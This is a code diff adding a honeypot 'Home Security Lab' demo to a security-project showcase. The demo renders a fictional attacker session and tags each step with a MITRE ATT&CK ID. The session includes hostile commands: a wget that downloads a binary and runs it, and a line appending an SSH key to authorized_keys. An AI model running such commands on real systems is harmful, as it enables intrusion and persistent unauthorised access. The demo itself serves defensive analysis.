@@ -482,8 +482,36 @@ const dnsServerFlow = pipeline({
   footLines: ['A detector reads', 'the log each minute'],
 });
 
-export const demos = { 'agent-firewall': firewallDemo, threatlens: threatlensDemo, 'access-review': accessReviewDemo, 'mcp-security-scanner': scannerDemo, 'islamabad-open-world': islamabadDemo, 'two-pots': twoPotsDemo, 'vuln-triage': vulnTriageDemo, 'aws-misconfig-auditor': awsAuditorDemo, 'prompt-injection-guard': promptGuardDemo, 'phishing-url-detector': phishingDemo, 'network-intrusion-detection': intrusionDemo, 'log-anomaly-detection': logAnomalyDemo, 'dns-server-python': dnsServerDemo };
-export const flows = { 'agent-firewall': firewallFlow, threatlens: threatlensFlow, 'access-review': accessReviewFlow, 'mcp-security-scanner': scannerFlow, 'islamabad-open-world': islamabadFlow, 'two-pots': twoPotsFlow, 'vuln-triage': vulnTriageFlow, 'aws-misconfig-auditor': awsAuditorFlow, 'prompt-injection-guard': promptGuardFlow, 'phishing-url-detector': phishingFlow, 'network-intrusion-detection': intrusionFlow, 'log-anomaly-detection': logAnomalyFlow, 'dns-server-python': dnsServerFlow };
+// Session a1b2c3 from the project's made-up test logs, and the tags `honeylab show` gives it.
+function homeLabDemo() {
+  const typed = ['uname -a; cat /proc/cpuinfo', 'wget http://…/x86; ./x86', 'echo "ssh-rsa AAAA…" >> authorized_keys'];
+  const tags = [['Asked what machine it is', 'T1082'], ['Downloaded a program', 'T1105'], ['Added its own SSH key', 'T1098.004']];
+  const rows = (list, draw) => list.map((item, i) => draw(item, 158 + i * 50)).join('');
+  const off = `
+    ${text(28, 50, 'What the attacker typed', 'soft')}${box(28, 66, 584, 214)}
+    ${text(50, 108, 'root / root', 'mono bold')}${rows(typed, (line, y) => text(50, y, line, 'mono'))}
+    ${text(28, 330, 'Nine seconds. What happened here?', 'bold')}`;
+  const on = `
+    ${text(28, 50, 'The incident', 'soft')}${box(28, 66, 584, 214, 'tint-bad box-bad')}
+    ${text(50, 108, 'Got in as root on the third try', 'bold bad')}${text(590, 108, 'T1110.001', 'end mono')}${rows(tags, ([what, id], y) => text(50, y, what) + text(590, y, id, 'end mono'))}
+    ${text(28, 330, 'Four steps, each tied to a known technique.', 'bold good')}`;
+  return `<svg viewBox="0 0 640 362" class="visual" role="img" aria-label="An attacker logs in as root and types three commands. The report turns them into four steps with MITRE ATT and CK ids: password guessing, asking what machine it is, downloading a program, and adding its own SSH key.">
+    <g class="scene-off">${off}</g><g class="scene-on">${on}</g>
+  </svg>`;
+}
+
+const homeLabFlow = pipeline({
+  title: 'Home Security Lab',
+  from: ['Attacker', 'over SSH'],
+  steps: [['Fake shell', 'Cowrie records'], ['Sort sessions', 'Who did what'], ['Tag them', '16 techniques'], ['Group them', 'Same campaign']],
+  to: ['Report', 'to share'],
+  side: { at: 2, name: 'Rules with evidence', note: 'No evidence, no tag', short: ['Rules', 'With evidence'] },
+  foot: 'If a real address would end up in the report, nothing is written',
+  footLines: ['No address gets', 'into the report'],
+});
+
+export const demos = { 'agent-firewall': firewallDemo, threatlens: threatlensDemo, 'access-review': accessReviewDemo, 'mcp-security-scanner': scannerDemo, 'islamabad-open-world': islamabadDemo, 'two-pots': twoPotsDemo, 'vuln-triage': vulnTriageDemo, 'aws-misconfig-auditor': awsAuditorDemo, 'prompt-injection-guard': promptGuardDemo, 'phishing-url-detector': phishingDemo, 'network-intrusion-detection': intrusionDemo, 'log-anomaly-detection': logAnomalyDemo, 'dns-server-python': dnsServerDemo, 'home-security-lab': homeLabDemo };
+export const flows = { 'agent-firewall': firewallFlow, threatlens: threatlensFlow, 'access-review': accessReviewFlow, 'mcp-security-scanner': scannerFlow, 'islamabad-open-world': islamabadFlow, 'two-pots': twoPotsFlow, 'vuln-triage': vulnTriageFlow, 'aws-misconfig-auditor': awsAuditorFlow, 'prompt-injection-guard': promptGuardFlow, 'phishing-url-detector': phishingFlow, 'network-intrusion-detection': intrusionFlow, 'log-anomaly-detection': logAnomalyFlow, 'dns-server-python': dnsServerFlow, 'home-security-lab': homeLabFlow };
 
 const wide = {
   'agent-firewall': () => `
